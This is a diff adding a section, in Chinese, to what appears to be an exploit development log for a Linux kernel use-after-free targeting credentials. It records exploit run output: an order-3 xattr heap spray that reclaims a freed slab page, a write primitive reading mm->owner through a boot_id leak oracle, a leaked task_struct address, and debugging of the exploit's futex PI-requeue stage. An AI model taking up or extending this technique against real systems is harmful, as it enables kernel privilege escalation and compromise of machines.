@@ -513,6 +513,28 @@ slab 还有 20~30 个空槽，第一次释放既不冻结也不进链，后面�
   与之前 1/3 成功的观测一致（spray 没抢到页）。
 
 
+---
+
+## 九·七补、order-3 spray 命中 + 第一次写读回活子进程的 task（`gl-cred-r24`）
+
+```
+[reclaim] DIAG after target emptied (tight): total=1584 slabs=44 partial=13
+[reclaim] spray armed=1
+[reclaim] tight spray: xattr=256          ← ~32 KiB 载荷，order-3，命中
+[gl] write1 (read mm->owner) rc=0
+[gl] boot_id after write1: 809f0978-d4ff-ffff-b8e7-06b68cffffff
+[gl] mm->owner = 0xffffffd478099f80       ← 活子进程 B 的 task_struct
+```
+
+把 xattr 载荷从 8160（kmalloc-8192，order-1）改成 32700 之后，
+`kmalloc_large()` 直接 `alloc_pages(order=3)`，只能由刚释放的那块 32 KiB 满足
+⇒ 第一次指针写落到了我们控制的假锁上，`boot_id` oracle 读出了 `mm->owner`。
+
+（后半段 `write2/3` 失败的原因是另一个 bug：`gl_write()` 的 futex 字是全局的，
+而它不回收线程——第二次调用与第一次还活着的 owner/waiter 撞在同一对 futex 上，
+`CMP_REQUEUE_PI` 返回 1 而不是 `-EDEADLK`。已改成每次调用一个独立 slot。）
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
